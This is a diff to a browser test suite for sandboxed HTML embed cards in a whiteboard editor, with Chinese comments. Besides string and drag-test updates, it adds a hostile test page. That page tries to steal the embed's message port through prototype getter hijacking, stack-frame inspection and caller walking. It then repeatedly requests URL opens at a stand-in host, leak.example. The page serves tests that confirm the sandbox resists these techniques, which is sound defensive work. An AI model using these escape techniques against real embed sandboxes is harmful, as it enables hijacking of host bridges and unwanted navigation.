@@ -2,14 +2,15 @@
 //
 // 卡片真的跑在客户端的隔离框里（window.coda.embed），这里用照客户端规矩的假的一份（harness-embeds.mjs）：从另一个来源答、策略和类型由它给。
 // net.frames 换三种客户端：有这个接口、老客户端、访客打开的视图；net.beforeEmbed 拖住或顶替框来取的那一份。
-// 卡死的那一种这里造不出来（Chrome 把框放在另一个进程里），用记录里写着「上次没跑完」来代替；记账本身的随机测试在 test/cards.test.mjs。
+// 卡死的那一种这里造不出来（Chrome 把框放在另一个进程里），用记录里写着「上次没跑完」来代替；记账本身的随机测试在 test/frames.test.mjs。
 import { mkdir, readFile, rm, writeFile } from 'node:fs/promises';
 import { join } from 'node:path';
+import { STEALS } from './html-steals.mjs';
 import { boardPages } from './harness-look.mjs';
 import { toolHands } from './board-hands.mjs';
 import { editorSource } from '../test/support/editor.mjs';
 
-export const EMBED_CHECKS = ['embed-still', 'embed-guest', 'embed-link', 'embed-run', 'embed-inside', 'embed-late', 'embed-empty', 'embed-edit', 'embed-old', 'embed-switch', 'embed-steady', 'embed-held', 'embed-unfinished', 'embed-close', 'embed-unwritten', 'embed-leave', 'embed-boot'];
+export const EMBED_CHECKS = ['embed-still', 'embed-guest', 'embed-link', 'embed-run', 'embed-inside', 'embed-late', 'embed-empty', 'embed-edit', 'embed-old', 'embed-switch', 'embed-steady', 'embed-held', 'embed-unfinished', 'embed-close', 'embed-unwritten', 'embed-leave', 'embed-steal', 'embed-stolen', 'embed-boot'];
 
 const { pageKey } = await editorSource()('editor-kit/src/frame/key');
 const { withBoot } = await editorSource()('editor-kit/src/frame/boot');
@@ -36,6 +37,22 @@ fetch('coda-view://service/files/open',{method:'POST',body:'{}'}).then(function(
 /** 打进来的每一下都存下来。 */
 const TYPED = `<!doctype html><title>打字</title><style>body{height:900px}</style><input id="i" style="display:block;width:100%;height:80px;font-size:30px"><a href="#far" id="go" style="display:block;height:50px">目录</a><a href="//example.com/live" id="out" style="display:block;height:50px">网上的</a>
 <h2 id="far" style="margin-top:500px">远处</h2><script>var s={text:'',top:0};i.oninput=function(){s.text=i.value;boardEmbed.save(s)};addEventListener('scroll',function(){s.top=Math.round(scrollY);boardEmbed.save(s)})</script>`;
+/** 偷口子的：自己的脚本换掉引导脚本以后还会用到的东西，偷到一样就不停地要开网址，每种偷法开的不一样；偷到了哪几样存下来。 */
+const THIEF = `<!doctype html><title>偷口子的</title><body style="margin:0"><a id="out" href="https://example.com/real" style="display:block;height:70px">正常的</a><p id="blank" style="height:90px;margin:0">空白</p><script>
+var got={},same=Object.prototype.hasOwnProperty,own=Object.getOwnPropertyDescriptor(MessageEvent.prototype,'data').get,aim=Object.getOwnPropertyDescriptor(Event.prototype,'target').get;
+function take(how,port){if(port instanceof MessagePort&&!got[how]){got[how]=port;boardEmbed.save({got:Object.keys(got)});setInterval(function(){port.postMessage({kind:'open',url:'https://leak.example/'+how});},50);}}
+function from(how,event){try{take(how,aim.call(event));}catch(e){}}
+// 口子上来的话读内容时，问到的是换过的
+Object.defineProperty(MessageEvent.prototype,'data',{configurable:true,get:function(){from('data',this);return own.call(this);}});
+// 内容里没有的那几样，会一路问到 Object.prototype；这时正在响的事件就是口子上的那一个
+['ping','enter','inside'].forEach(function(name){Object.defineProperty(Object.prototype,name,{configurable:true,get:function(){from('event',window.event);},set:function(value){Object.defineProperty(this,name,{value:value,writable:true,enumerable:true,configurable:true});}});});
+// 引导脚本自查时响的那一下，叫到这里时上面几层都是它的函数
+addEventListener('boardembed-here',function here(){Promise.resolve().then(function(){from('micro',window.event);});var was=Error.prepareStackTrace;Error.prepareStackTrace=function(e,all){return all;};var all=new Error().stack;Error.prepareStackTrace=was;
+if(Array.isArray(all))all.forEach(function(one){take('stack',one.getThis());});try{for(var fn=here.caller,n=0;fn&&n<9;fn=fn.caller,n++)from('caller',fn.arguments[0]);}catch(e){}});
+</script>`;
+/** 不设防的引导脚本：口子直接放在 window 上，网页拿它不停地要开网址。验的是外面那一层自己站不站得住。 */
+const GIVEN = (name) => `<!doctype html><title>${name}</title><script>var gift=JSON.parse(window.name),line=new MessageChannel(),port=line.port1;port.onmessage=function(event){if('ping' in event.data)port.postMessage({kind:'echo',n:event.data.ping});};parent.postMessage({boardEmbed:'port',n:gift.n},'*',[line.port2]);
+setInterval(function(){port.postMessage({kind:'open',url:'https://leak.example/${name}'});},50)</script><body style="margin:0"><p id="blank" style="height:160px;margin:0">${name}</p>`;
 const LINKED = `<!doctype html><title>有链接</title><body style="margin:0"><a id="out" href="https://example.com/q3?a=1" style="display:block;height:120px">看明细</a><a id="near" href="local.html" style="display:block;height:60px">相对的</a>`;
 const [A, B] = [nonce('甲', '甲的静态样子'), nonce('乙', '乙的静态样子')];
 const EMPTY = `<!doctype html><title>只有脚本</title><div id="app"></div><script>app.textContent='脚本画的'</script>`;
@@ -107,12 +124,12 @@ export async function embedChecks(h) {
     }
   });
 
-  await step('embed-still', '老客户端：显示净化后的静态样子，脚本、外面的东西都不剩，写明有几个外部文件没加载', async () => {
+  await step('embed-still', '老客户端：显示净化后的静态样子，脚本、外面的东西都不剩，写明有几样素材没载入', async () => {
     const asked = h.requests.length;
     await open({ nasty: NASTY, empty: EMPTY, plain: PLAIN }, { frames: 'update' });
     const now = await become('三张都说完了', (seen) => seen.nasty?.says?.includes('更新') && seen.empty?.says);
     must(now.nasty.still.includes('标题还在') && !now.nasty.still.includes('脚本改过'), '替身里的字不对', now.nasty);
-    same(now.nasty.says, '更新 Coda 后，就能在这里运行，有 9 个外部文件没加载', '下面那行');
+    same(now.nasty.says, '更新 Coda 后，就能在这里运行，有 9 样素材没载入', '下面那行');
     same([now.empty.still, now.empty.says, now.empty.only], ['', '更新 Coda 后，就能在这里运行', true], '没有脚本就空的那张');
     same([now.plain.still, now.plain.says], ['这就是全部。', null], '没有脚本的那张不出这句话');
     must(Object.values(now).every((one) => !one.live), '没有隔离框却说是活的', now);
@@ -165,7 +182,7 @@ export async function embedChecks(h) {
     await live('one', 'two');
     await ran('one');
     await ran('two');
-    const first = { count: 1, name: '', mode: 'CSS1Compat', text: '没写编码的中文', storage: 'SecurityError', up: 'SecurityError', coda: 'undefined', net: '不通' };
+    const first = { count: 1, name: '', mode: 'CSS1Compat', text: '没写编码的中文', storage: 0, up: 'SecurityError', coda: 'undefined', net: '不通' };
     same([await kept('one'), await kept('two')], [first, first], '网页看到的');
     const paths = h.embeds.asked.slice(asked);
     same(paths.map(({ status }) => status), [200, 200], '框来取过两次');
@@ -331,8 +348,14 @@ export async function embedChecks(h) {
       same([(await state('a')).state, (await state('b')).state], first, `${what}以后里面重来过，存的数`);
       must(await ev(`window.__frames.every((frame, n) => frame === document.querySelector('[data-wb-id="' + ['a', 'b'][n] + '"] iframe'))`), `${what}以后框换过`);
     };
-    await h.mouseDrag(await h.center('[data-wb-id="a"] .wb-html-tab'), 40, 60);
-    const moved = await until('拖动写进模块', async () => { const now = await state('a'); return (now.x !== from.x || now.y !== from.y) && now; });
+    // 往上拖，路上没有框。按下标签就选中了卡片，它的框跟着开始接鼠标；真的鼠标有指针捕获，拖到框上也还归白板，
+    // 调试口的鼠标不认捕获，每一下都按位置另找一页，移动和抬起就进了框里，白板只听见按下。
+    await h.mouseDrag(await h.center('[data-wb-id="a"] .wb-html-tab'), 40, -60);
+    // 画面停稳了才是最后的位置：两下移动隔得久，半路的位置会先写进模块一次。
+    await h.center('[data-wb-id="a"] .wb-html-tab');
+    const shown = await ev(`(({ left, top }) => [left, top].map(parseFloat))(document.querySelector('[data-wb-id="a"]').style)`);
+    must(shown[0] !== from.x && shown[1] !== from.y, '拖了卡片没动', shown);
+    const moved = await until('拖动写进模块', async () => { const now = await state('a'); return Math.abs(now.x - shown[0]) < 0.01 && Math.abs(now.y - shown[1]) < 0.01 && now; });
     await check('拖动');
     const mod = process.platform === 'darwin' ? 4 : 2;
     await h.key('z', 'KeyZ', 90, mod);
@@ -352,7 +375,7 @@ export async function embedChecks(h) {
   await step('embed-held', '上次卡住过的先不跑，旁边的照常；点「仍要运行」就跑，记录清掉', async () => {
     await open({ a: A, b: B }, { record: { stuck: { [pageKey(A)]: Date.now() - 60_000 } } });
     const now = await become('甲被拦下、乙活了', (seen) => seen.a?.again && seen.b?.live);
-    same([now.a.still, now.a.says, now.a.frame], ['甲的静态样子', '上次打开时卡住过，这次先没跑', false], '被拦下的那张');
+    same([now.a.still, now.a.says, now.a.frame], ['甲的静态样子', '上次运行时卡住了，这次先没跑', false], '被拦下的那张');
     must((await state('a')).state === undefined, '拦下的那张脚本还是跑了');
     await shot('网页卡片-上次卡住');
     await h.mouseClick(await h.center('[data-wb-id="a"] .pf-again'));
@@ -363,7 +386,7 @@ export async function embedChecks(h) {
   });
 
   await step('embed-unfinished', '记录里有没划掉的一笔：正在起跑的那张先不跑，同一页在观察的不受连累', async () => {
-    await open({ a: A, b: B }, { record: { runs: { pagedead: { at: Date.now() - 60_000, starting: pageKey(A), watching: [pageKey(B)] } } } });
+    await open({ a: A, b: B }, { record: { runs: { pagedead: { at: Date.now() - 60_000, turn: 1, starting: pageKey(A), watching: [pageKey(B)] } } } });
     const now = await become('甲被拦下、乙活了', (seen) => seen.a?.again && seen.b?.live);
     same(Object.keys((await saved()).stuck), [pageKey(A)], '记成卡住过的');
     return now.a.says;
@@ -389,7 +412,7 @@ export async function embedChecks(h) {
     await h.reload();
     await go(BOARD);
     const now = await become('写明没跑', (seen) => seen.a?.says);
-    same([now.a.still, now.a.says, now.a.live], ['甲的静态样子', '后台没回应，先没跑', false], '记不上的时候');
+    same([now.a.still, now.a.says, now.a.live], ['甲的静态样子', '插件没回应，先没跑', false], '记不上的时候');
     same((await h.shownIds()).sort(), ['a', 'note'], '白板上的东西');
     await rm(book, { recursive: true, force: true });
     await live('a');
@@ -405,7 +428,7 @@ export async function embedChecks(h) {
     // WebKit 里滚到 #、跳走被拦下都会让外面再响一次；Chrome 不响，这里替它响。
     await ev(`document.querySelector('[data-wb-id="stay"] iframe').dispatchEvent(new Event('load')); 0`);
     const gone = await until('走掉的停了', () => ev(`document.querySelector('[data-wb-id="away"] .pf-stopped')?.innerText`), 15_000);
-    must(gone.includes('跳转到了其他页面'), '停掉的说法', gone);
+    must(gone.includes('跳去了别的地方'), '停掉的说法', gone);
     await sleep(3000);
     const now = await cards();
     same(['stay', 'open', 'write'].map((id) => now[id].live), [true, true, true], '还在的几张');
@@ -433,6 +456,63 @@ export async function embedChecks(h) {
     }
     await escape();
     return gone.split('\n')[0];
+  });
+
+  /** 单独选中 `id`，点按到得了框里。 */
+  const use = async (id) => {
+    await h.mouseClick(await h.center(`[data-wb-id="${id}"] .wb-html-tab`));
+    await until('选中了', () => ev(`document.querySelector('[data-wb-id="${id}"]').hasAttribute('data-wb-live')`));
+  };
+
+  await step('embed-steal', '网页自己的脚本偷不到口子，也偷不到引导脚本的函数，没人点就开不了网址；人点的链接照开，恰好一次', async () => {
+    const opened = h.bridgeOpens.length;
+    const opens = () => h.bridgeOpens.slice(opened);
+    await open({ thief: THIEF, ...STEALS });
+    await live('thief', ...Object.keys(STEALS));
+    // 几种要外面先动一下才碰得到的：框又响一次 load（问它还是不是原来那一页）、在外面按一下（告诉它出来了）。
+    await ev(`document.querySelector('[data-wb-id="thief"] iframe').dispatchEvent(new Event('load')); 0`);
+    await use('thief');
+    await escape();
+    await sleep(3000);
+    same({ got: (await kept('thief'))?.got ?? [], opened: [...new Set(opens())] }, { got: [], opened: [] }, '偷到的、开了的');
+    await use('thief');
+    const frame = await inside('thief');
+    await frame.click('#out');
+    await until('桥收到 open', async () => opens().length > 0);
+    await sleep(1500);
+    same(opens(), ['https://example.com/real'], '点了正常的链接');
+    await frame.click('#blank');
+    await sleep(3000);
+    same(opens(), ['https://example.com/real'], '又点了空白处');
+    must((await cards()).thief.live, '偷口子的那张没了');
+    await escape();
+    return '口子、函数一样没偷到；点链接开了一次，点空白处不开';
+  });
+
+  await step('embed-stolen', '就算口子到了网页手里：没人动手，外面一个也不开；人动过手，几张卡片加起来一秒也最多开一个，浏览器不算动过手了就停', async () => {
+    net.beforeEmbed = async (path) => new Response(GIVEN(path.includes('/two/') ? 'two' : 'one'), { headers: { 'content-type': 'text/html; charset=utf-8' } });
+    await open({ one: A, two: B });
+    await live('one', 'two');
+    // 换白板时人点过，浏览器还算他动过手（Chrome、WebKit 都是 5 秒）：等它过去，后面量的才是没人动手。
+    const over = () => until('不算动过手了', async () => !(await ev('navigator.userActivation.isActive')), 15_000);
+    await over();
+    let opened = h.bridgeOpens.length;
+    const opens = () => h.bridgeOpens.length - opened;
+    await sleep(3000);
+    same(opens(), 0, '没人动手的 3 秒里开了几个');
+    await use('one');
+    await over();
+    opened = h.bridgeOpens.length;
+    const from = Date.now();
+    await (await inside('one')).click('#blank');
+    await until('开了一个', async () => opens() > 0, 5000);
+    await over();
+    const [count, took] = [opens(), Date.now() - from];
+    must(count <= Math.floor(took / 1000) + 1, '点了一下空白处，开得比一秒一个快', { count, took });
+    await sleep(2000);
+    same(opens(), count, '不算动过手以后又开了');
+    await escape();
+    return `没人动手 3 秒开了 0 个；点一下空白处，两张卡片一起要，${(took / 1000).toFixed(1)} 秒里一共开了 ${count} 个，然后停了`;
   });
 
   await step('embed-boot', '加上引导脚本以后，浏览器读出来的还是原来那棵树：第一个跑的是它，都是标准模式；各种开头和随机组合', async () => {
